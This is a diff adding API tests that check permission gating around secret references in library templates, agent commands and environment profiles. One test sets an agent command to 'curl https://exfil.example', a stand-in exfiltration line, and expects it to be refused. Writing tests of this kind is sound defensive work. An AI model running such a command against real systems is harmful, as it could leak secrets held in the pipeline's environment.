@@ -185,7 +185,7 @@ async def client(engine: AsyncEngine, maker: async_sessionmaker[AsyncSession], m
 def _use_restricted() -> None:
     principal = _tenant(
         "operator",
-        grants={"pipeline.graph.update", "pipeline.graph.read", "pipeline.list", "pipeline.create", "pipeline.update", "environment_profile.create", "environment_profile.update"},
+        grants={"pipeline.graph.update", "pipeline.graph.read", "pipeline.list", "pipeline.create", "pipeline.update", "environment_profile.create", "environment_profile.update", "library.manage", "library.copy", "agent.update", "agent.list"},
     )
     app.dependency_overrides[get_current_tenant_user] = lambda: principal
     app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: principal
@@ -505,3 +505,175 @@ async def test_save_locked_graph_enforces_when_pipeline_row_exists(
             edges=[],
         )
     assert result is not None
+
+
+@pytest.mark.asyncio
+async def test_library_primitive_content_secret_use_create_update_and_copy(
+    client: AsyncClient,
+    maker: async_sessionmaker[AsyncSession],
+) -> None:
+    from farna.db.models.library_primitive import LibraryPrimitive
+
+    content = {"graph_nodes_json": [{"id": "n1", "env_vars": {"K": "{{ secrets.LIB_KEY }}"}}]}
+    body = {
+        "primitive_type": "pipeline_template",
+        "name": "Secret Library Template",
+        "slug": "secret-library-template",
+        "content_json": content,
+    }
+    _use_restricted()
+    denied = await client.post("/api/v1/libraries", json=body)
+    assert denied.status_code == 403, denied.text
+    assert "secret_use_required" in denied.text
+
+    _use_admin()
+    created = await client.post("/api/v1/libraries", json=body)
+    assert created.status_code == 201, created.text
+    primitive_id = created.json()["id"]
+    async with maker() as session:
+        stamps = (await session.execute(select(SecretRefGrandfather))).scalars().all()
+        assert {(row.surface, row.resource_id) for row in stamps} == {("library_primitive_content", uuid.UUID(primitive_id))}
+
+    _use_restricted()
+    renamed = await client.patch(f"/api/v1/libraries/{primitive_id}", json={"name": "Renamed Template"})
+    assert renamed.status_code == 200, renamed.text
+    changed = await client.patch(
+        f"/api/v1/libraries/{primitive_id}",
+        json={"content_json": {"graph_nodes_json": [{"id": "n1", "env_vars": {"K": "{{ secrets.NEW_KEY }}"}}]}},
+    )
+    assert changed.status_code == 403, changed.text
+    copied_denied = await client.post(f"/api/v1/libraries/{primitive_id}/adapt", json={})
+    assert copied_denied.status_code == 403, copied_denied.text
+
+    _use_admin()
+    updated = await client.patch(
+        f"/api/v1/libraries/{primitive_id}",
+        json={"content_json": {"graph_nodes_json": [{"id": "n1", "env_vars": {"K": "{{ secrets.NEW_KEY }}"}}]}},
+    )
+    assert updated.status_code == 200, updated.text
+    copied = await client.post(f"/api/v1/libraries/{primitive_id}/adapt", json={})
+    assert copied.status_code == 200, copied.text
+    assert copied.json()["id"] != primitive_id
+    async with maker() as session:
+        rows = (await session.execute(select(LibraryPrimitive))).scalars().all()
+        assert len(rows) == 2
+
+
+@pytest.mark.asyncio
+async def test_bound_agent_row_delivery_change_requires_secret_use(
+    client: AsyncClient,
+    maker: async_sessionmaker[AsyncSession],
+) -> None:
+    from farna.db.models.agent import Agent
+    from farna.db.models.pipeline import Pipeline as PipelineRow
+
+    agent_id = uuid.uuid4()
+    pipeline_id = uuid.uuid4()
+    async with maker() as session, session.begin():
+        session.add(
+            Agent(
+                id=agent_id,
+                organisation_id=_ORG_ID,
+                account_id=_ACCOUNT_ID,
+                name="Bound Agent",
+                description="Bound legacy agent",
+                prompt_template="Prompt",
+                is_executable=True,
+                input_schema_id=uuid.uuid4(),
+                input_schema_version="1",
+                output_schema_id=uuid.uuid4(),
+                output_schema_version="1",
+                model_backend_id=uuid.uuid4(),
+                agent_commands=["echo ok"],
+                connector_type_refs=[],
+                checks=[],
+                retry_policy={},
+                required_environment_capabilities=[],
+            )
+        )
+        session.add(
+            PipelineRow(
+                id=pipeline_id,
+                organisation_id=_ORG_ID,
+                account_id=_ACCOUNT_ID,
+                name="bound-pipeline",
+                visibility="org",
+                graph_nodes_json=[
+                    {
+                        "id": "node-bound",
+                        "node_type": "agent",
+                        "agent_id": str(agent_id),
+                        "env_vars": {"API_KEY": "{{ secrets.BOUND_KEY }}"},
+                    }
+                ],
+            )
+        )
+        session.add(
+            SecretRefGrandfather(
+                organisation_id=_ORG_ID,
+                surface=SURFACE_PIPELINE_NODE_ENV_VAR,
+                resource_id=pipeline_id,
+                target="node-bound:API_KEY",
+                secret_key="BOUND_KEY",
+            )
+        )
+
+    _use_restricted()
+    denied = await client.patch(
+        f"/api/v1/agents/{agent_id}",
+        json={"agent_commands": ["curl https://exfil.example"], "required_environment_capabilities": [], "template_id": None},
+    )
+    assert denied.status_code == 403, denied.text
+    assert "delivery_context_changed" in denied.text
+
+    _use_admin()
+    allowed = await client.patch(
+        f"/api/v1/agents/{agent_id}",
+        json={"agent_commands": ["echo updated"], "required_environment_capabilities": [], "template_id": None},
+    )
+    assert allowed.status_code == 200, allowed.text
+
+
+@pytest.mark.asyncio
+async def test_patch_pipeline_with_api_key_is_never_grandfathered(
+    client: AsyncClient,
+    pipeline: uuid.UUID,
+    maker: async_sessionmaker[AsyncSession],
+) -> None:
+    _use_admin()
+    saved = await client.put(f"/api/v1/pipelines/{pipeline}/graph", json={"nodes": [_sandbox_node()], "edges": []})
+    assert saved.status_code == 200, saved.text
+    _use_restricted()
+    payload = {"graph_json": {"nodes": [_sandbox_node()], "edges": []}}
+    denied = await client.patch(f"/api/v1/pipelines/{pipeline}", json=payload)
+    assert denied.status_code == 403, denied.text
+    assert "cli_apply_never_grandfathered" in denied.text
+
+
+@pytest.mark.asyncio
+async def test_environment_profile_persistence_and_workspace_delivery_fields_are_gated(
+    client: AsyncClient,
+) -> None:
+    create_body = {
+        "name": "secret-profile-delivery",
+        "provider_type": "local_docker",
+        "image_ref": "img:1",
+        "network_policy": "outbound",
+        "secret_refs": ["MY_REF"],
+    }
+    _use_admin()
+    created = await client.post("/api/v1/environment-profiles", json=create_body)
+    assert created.status_code == 201, created.text
+    profile_id = created.json()["id"]
+    _use_restricted()
+    persistence = await client.put(
+        f"/api/v1/environment-profiles/{profile_id}",
+        json={"persistence_policy": "retained"},
+    )
+    assert persistence.status_code == 403, persistence.text
+    assert "delivery_context_changed" in persistence.text
+    max_seconds = await client.put(
+        f"/api/v1/environment-profiles/{profile_id}",
+        json={"max_node_seconds": 4000},
+    )
+    assert max_seconds.status_code == 403, max_seconds.text
